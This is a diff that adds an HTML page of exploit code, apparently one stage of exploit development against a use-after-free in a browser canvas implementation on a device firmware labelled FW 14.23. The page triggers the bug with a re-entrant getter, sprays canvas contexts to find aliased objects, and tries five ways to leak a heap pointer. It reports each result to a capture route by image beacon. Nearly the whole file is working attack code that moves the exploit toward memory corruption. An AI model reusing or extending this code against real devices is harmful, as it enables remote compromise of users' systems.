@@ -1,0 +1,290 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width">
+<meta http-equiv="Cache-Control" content="no-cache,no-store,must-revalidate">
+<title>F5 canvas info leak</title>
+</head>
+<body style="margin:0;background:#000">
+<pre id="out" style="position:fixed;inset:0;overflow:auto;margin:0;padding:8px;box-sizing:border-box;background:#000;color:#0f0;font:12px monospace;white-space:pre-wrap">F5: canvas UAF info-leak strategies (p635e adapted, FW 14.23)</pre>
+<script>
+'use strict';
+/*
+  F5: CVE-2026-43720 info-leak escalation on FW 14.23 — p635e adapted.
+  Goal: a heap pointer as a JS number (the sole blocker per
+  details/analysis/batch1_cve2026_43720_xref.md).
+
+  A) Pixel readback: anomalies in alias-canvas pixels; cross-draw inner→alias;
+     inner's own 1x1 read (stale backing?).
+  B) Shadow offset mismatch: shadow* fields do NOT alias on 14.23 (f4/p629);
+     check whether they read back POINTER-LIKE values anyway (B-PTR).
+  C) createLinearGradient/createPattern through alias (object identity via
+     inner); createImageData nonzero-byte scan (uninitialized backing leak).
+  D) toDataURL: UAF canvas vs alias canvas (same serialization?).
+  E) Double UAF: do inner1 and inner2 alias the SAME spray object (overlap)
+     or adjacent ones (gap)?
+
+  Beacons: image /beacon/F5-<tag>?d=... (serve.py capture route).
+  CRASH_CLASS: MODERATE — alias reads on reclaimed heap, no raw derefs.
+*/
+var O = document.getElementById('out');
+function say(s) { O.textContent += '\n' + s; }
+function bk(tag, d) {
+  var msg = tag + (d !== undefined ? ' ' + String(d).slice(0, 800) : '');
+  say(msg);
+  try {
+    new Image().src = '/beacon/F5-' + encodeURIComponent(tag) +
+      '?d=' + encodeURIComponent(String(d === undefined ? '' : d).slice(0, 800));
+  } catch (e) {}
+}
+bk('START', navigator.userAgent.slice(0, 90));
+
+function f64hex(v) {
+  try {
+    var buf = new ArrayBuffer(8);
+    new Float64Array(buf)[0] = v;
+    var u = new Uint32Array(buf);
+    return ((u[1] >>> 0).toString(16)).padStart(8, '0') +
+           ((u[0] >>> 0).toString(16)).padStart(8, '0');
+  } catch (e) { return 'ERR'; }
+}
+function isPointerLike(v) {
+  if (typeof v !== 'number' || v !== v) return false;
+  var buf = new ArrayBuffer(8);
+  new Float64Array(buf)[0] = v;
+  var hi = new Uint32Array(buf)[1];
+  return (hi >= 0xFFFF8000 && hi < 0xFFFFFFFF) ||
+         (hi >= 0x7F000000 && hi <= 0x7FFFFFFF) ||
+         (hi >= 0x00007F00 && hi <= 0x00007FFF);
+}
+function triggerUAF() {
+  var inner = null;
+  var cv = document.createElement('canvas');
+  cv.width = 1; cv.height = 1;
+  var opts = {};
+  Object.defineProperty(opts, 'alpha', {
+    get: function () { inner = cv.getContext('2d'); return true; }
+  });
+  try { cv.getContext('bitmaprenderer', opts); } catch (e) {}
+  return { inner: inner, canvas: cv };
+}
+function findAlias(inner, spray, sent, getKey) {
+  try { inner.lineWidth = sent; } catch (e) {}
+  for (var i = 0; i < spray.length; i++) {
+    try { if (getKey(spray[i]).lineWidth === sent) return i; } catch (e) {}
+  }
+  return -1;
+}
+
+var tc = document.createElement('canvas');
+if (!tc.getContext('bitmaprenderer')) { bk('DEAD', 'no bmr'); throw new Error('no bmr'); }
+bk('P0', 'bmr OK');
+tc = null;
+
+/* ===== A: pixel readback ===== */
+bk('A-START', 'pixel readback');
+var uafA = triggerUAF();
+if (!uafA.inner) { bk('A-FAIL', 'no inner'); } else {
+  var sprayA = [];
+  for (var i = 0; i < 200; i++) {
+    var c = document.createElement('canvas');
+    c.width = 32; c.height = 32;
+    var ctx = c.getContext('2d');
+    if (ctx) sprayA.push({ ctx: ctx, canvas: c });
+  }
+  var aliasA = findAlias(uafA.inner, sprayA, 5555.25, function (o) { return o.ctx; });
+  bk('A-ALIAS', aliasA >= 0 ? 'spray[' + aliasA + ']' : 'NONE');
+  if (aliasA >= 0) {
+    var af = sprayA[aliasA];
+    af.ctx.fillStyle = '#ff0000';
+    af.ctx.fillRect(0, 0, 32, 32);
+    try {
+      var imgd = af.ctx.getImageData(0, 0, 32, 32);
+      var anomalies = [];
+      for (var i = 0; i < imgd.data.length; i += 4) {
+        var r = imgd.data[i], g = imgd.data[i + 1], b = imgd.data[i + 2], a = imgd.data[i + 3];
+        if (r !== 255 || g !== 0 || b !== 0 || a !== 255) {
+          anomalies.push('px[' + (i / 4) + ']=' + r + ',' + g + ',' + b + ',' + a);
+          if (anomalies.length >= 10) break;
+        }
+      }
+      bk('A-PIXELS', anomalies.length > 0 ? anomalies.join(' ') : 'all red (clean)');
+    } catch (e) { bk('A-PIXELS', 'ERR:' + e.message); }
+    try {
+      uafA.inner.fillStyle = '#00ff00';
+      uafA.inner.fillRect(0, 0, 1, 1);
+      var imgd2 = af.ctx.getImageData(0, 0, 1, 1);
+      bk('A-CROSS-DRAW', 'inner green, alias reads: ' +
+        imgd2.data[0] + ',' + imgd2.data[1] + ',' + imgd2.data[2] + ',' + imgd2.data[3]);
+    } catch (e) { bk('A-CROSS-DRAW', 'ERR:' + e.message); }
+    try {
+      var imgd3 = uafA.inner.getImageData(0, 0, 1, 1);
+      bk('A-INNER-PIX', imgd3.data[0] + ',' + imgd3.data[1] + ',' + imgd3.data[2] + ',' + imgd3.data[3]);
+    } catch (e) { bk('A-INNER-PIX', 'ERR:' + e.message); }
+  }
+}
+bk('A-DONE', 'survived');
+
+/* ===== B: shadow offset mismatch ===== */
+bk('B-START', 'shadow mismatch');
+var uafB = triggerUAF();
+if (!uafB.inner) { bk('B-FAIL', 'no inner'); } else {
+  var sprayB = [];
+  for (var i = 0; i < 200; i++) {
+    var c = document.createElement('canvas');
+    c.width = 1; c.height = 1;
+    var ctx = c.getContext('2d');
+    if (ctx) sprayB.push(ctx);
+  }
+  var aliasB = findAlias(uafB.inner, sprayB, 6666.5, function (o) { return o; });
+  bk('B-ALIAS', aliasB >= 0 ? 'spray[' + aliasB + ']' : 'NONE');
+  if (aliasB >= 0) {
+    var ab = sprayB[aliasB];
+    ab.lineWidth = 1111; ab.miterLimit = 2222; ab.globalAlpha = 0.5;
+    ab.shadowBlur = 3333; ab.shadowOffsetX = 4444; ab.shadowOffsetY = 5555;
+    ab.lineDashOffset = 6666;
+    var readInner = {};
+    try { readInner.lw = uafB.inner.lineWidth; } catch (e) { readInner.lw = 'E'; }
+    try { readInner.ml = uafB.inner.miterLimit; } catch (e) { readInner.ml = 'E'; }
+    try { readInner.ga = uafB.inner.globalAlpha; } catch (e) { readInner.ga = 'E'; }
+    try { readInner.sb = uafB.inner.shadowBlur; } catch (e) { readInner.sb = 'E'; }
+    try { readInner.sox = uafB.inner.shadowOffsetX; } catch (e) { readInner.sox = 'E'; }
+    try { readInner.soy = uafB.inner.shadowOffsetY; } catch (e) { readInner.soy = 'E'; }
+    try { readInner.ldo = uafB.inner.lineDashOffset; } catch (e) { readInner.ldo = 'E'; }
+    bk('B-ALIAS-TO-INNER', JSON.stringify(readInner));
+    uafB.inner.shadowBlur = 7777;
+    uafB.inner.shadowOffsetX = 8888;
+    uafB.inner.shadowOffsetY = 9999;
+    var readAlias = {};
+    try { readAlias.sb = ab.shadowBlur; } catch (e) { readAlias.sb = 'E'; }
+    try { readAlias.sox = ab.shadowOffsetX; } catch (e) { readAlias.sox = 'E'; }
+    try { readAlias.soy = ab.shadowOffsetY; } catch (e) { readAlias.soy = 'E'; }
+    try { readAlias.lw = ab.lineWidth; } catch (e) { readAlias.lw = 'E'; }
+    try { readAlias.ml = ab.miterLimit; } catch (e) { readAlias.ml = 'E'; }
+    bk('B-INNER-TO-ALIAS', JSON.stringify(readAlias));
+    var sbv = readAlias.sb;
+    if (sbv === 7777) bk('B-SHADOW-SYNCED', 'shadow fields DO alias');
+    else if (sbv === 3333) bk('B-SHADOW-SEPARATE', 'shadow in separate drawing state');
+    else {
+      bk('B-SHADOW-CONFUSED', 'sb=' + sbv);
+      bk('B-SHADOW-HEX', 'sb=' + f64hex(sbv));
+      if (isPointerLike(sbv)) bk('B-PTR', 'shadowBlur POINTER-LIKE ' + f64hex(sbv));
+    }
+    var soxv = readAlias.sox;
+    if (isPointerLike(soxv)) bk('B-PTR2', 'shadowOffsetX POINTER-LIKE ' + f64hex(soxv));
+  }
+}
+bk('B-DONE', 'survived');
+
+/* ===== C: gradient/pattern/createImageData ===== */
+bk('C-START', 'gradient/pattern');
+var uafC = triggerUAF();
+if (!uafC.inner) { bk('C-FAIL', 'no inner'); } else {
+  var sprayC = [];
+  for (var i = 0; i < 200; i++) {
+    var c = document.createElement('canvas');
+    c.width = 1; c.height = 1;
+    var ctx = c.getContext('2d');
+    if (ctx) sprayC.push(ctx);
+  }
+  var aliasC = findAlias(uafC.inner, sprayC, 7777.25, function (o) { return o; });
+  bk('C-ALIAS', aliasC >= 0 ? 'spray[' + aliasC + ']' : 'NONE');
+  if (aliasC >= 0) {
+    var ac = sprayC[aliasC];
+    try {
+      var grad = ac.createLinearGradient(0, 0, 100, 100);
+      grad.addColorStop(0, '#ff0000');
+      grad.addColorStop(1, '#0000ff');
+      ac.fillStyle = grad;
+      var fs = uafC.inner.fillStyle;
+      bk('C-GRAD-FS', 'type=' + typeof fs + ' val=' + String(fs).slice(0, 80));
+      if (typeof fs === 'object' && fs !== null) {
+        bk('C-GRAD-OBJ', 'keys=' + Object.keys(fs).join(','));
+        bk('C-GRAD-STR', '' + fs);
+      }
+    } catch (e) { bk('C-GRAD', 'ERR:' + e.message); }
+    try {
+      var patCanvas = document.createElement('canvas');
+      patCanvas.width = 2; patCanvas.height = 2;
+      var patCtx = patCanvas.getContext('2d');
+      patCtx.fillStyle = '#ff00ff';
+      patCtx.fillRect(0, 0, 2, 2);
+      var pat = ac.createPattern(patCanvas, 'repeat');
+      ac.fillStyle = pat;
+      var fs2 = uafC.inner.fillStyle;
+      bk('C-PAT-FS', 'type=' + typeof fs2 + ' val=' + String(fs2).slice(0, 80));
+    } catch (e) { bk('C-PAT', 'ERR:' + e.message); }
+    try {
+      var cid = ac.createImageData(16, 16);
+      var nonzero = 0;
+      for (var i = 0; i < cid.data.length; i++) if (cid.data[i] !== 0) nonzero++;
+      bk('C-CID', 'createImageData(16,16) nonzero_bytes=' + nonzero + '/' + cid.data.length);
+      if (nonzero > 0) {
+        var dump = [];
+        for (var i = 0; i < cid.data.length && dump.length < 20; i++)
+          if (cid.data[i] !== 0) dump.push('[' + i + ']=' + cid.data[i]);
+        bk('C-CID-DUMP', dump.join(' '));
+      }
+    } catch (e) { bk('C-CID', 'ERR:' + e.message); }
+  }
+}
+bk('C-DONE', 'survived');
+
+/* ===== D: toDataURL ===== */
+bk('D-START', 'toDataURL');
+var uafD = triggerUAF();
+if (!uafD.inner) { bk('D-FAIL', 'no inner'); } else {
+  var sprayD = [];
+  for (var i = 0; i < 200; i++) {
+    var c = document.createElement('canvas');
+    c.width = 1; c.height = 1;
+    var ctx = c.getContext('2d');
+    if (ctx) sprayD.push({ ctx: ctx, canvas: c });
+  }
+  var aliasD = findAlias(uafD.inner, sprayD, 3333.75, function (o) { return o.ctx; });
+  bk('D-ALIAS', aliasD >= 0 ? 'spray[' + aliasD + ']' : 'NONE');
+  if (aliasD >= 0) {
+    try { bk('D-UAF-URL', uafD.canvas.toDataURL().slice(0, 120)); } catch (e) { bk('D-UAF-URL', 'ERR:' + e.message); }
+    try { bk('D-ALIAS-URL', sprayD[aliasD].canvas.toDataURL().slice(0, 120)); } catch (e) { bk('D-ALIAS-URL', 'ERR:' + e.message); }
+    try { bk('D-SAME', (uafD.canvas.toDataURL() === sprayD[aliasD].canvas.toDataURL()) ? 'YES' : 'NO'); } catch (e) {}
+  }
+}
+bk('D-DONE', 'survived');
+
+/* ===== E: double UAF overlap ===== */
+bk('E-START', 'double UAF overlap');
+var uaf1 = triggerUAF();
+var uaf2 = triggerUAF();
+if (!uaf1.inner || !uaf2.inner) {
+  bk('E-FAIL', 'inner1=' + !!uaf1.inner + ' inner2=' + !!uaf2.inner);
+} else {
+  var sprayE = [];
+  for (var i = 0; i < 200; i++) {
+    var c = document.createElement('canvas');
+    c.width = 1; c.height = 1;
+    var ctx = c.getContext('2d');
+    if (ctx) sprayE.push(ctx);
+  }
+  bk('E-SPRAY', sprayE.length);
+  var alias1 = findAlias(uaf1.inner, sprayE, 1234.5, function (o) { return o; });
+  var alias2 = findAlias(uaf2.inner, sprayE, 5678.5, function (o) { return o; });
+  bk('E-ALIASES', 'inner1->spray[' + alias1 + '] inner2->spray[' + alias2 + ']');
+  if (alias1 >= 0 && alias2 >= 0) {
+    if (alias1 === alias2) {
+      bk('E-OVERLAP', 'SAME SPRAY OBJECT — two JS wrappers one C++ context');
+      try {
+        uaf1.inner.lineWidth = 9999;
+        bk('E-CROSS', 'inner1.lw=9999 -> inner2.lw=' + uaf2.inner.lineWidth);
+      } catch (e) { bk('E-CROSS', 'ERR:' + e.message); }
+    } else {
+      bk('E-SEPARATE', 'different spray objects');
+      bk('E-ADJACENT', 'gap=' + Math.abs(alias2 - alias1));
+    }
+  }
+}
+bk('E-DONE', 'survived');
+bk('DONE', 'all phases complete');
+</script>
+</body>
+</html>
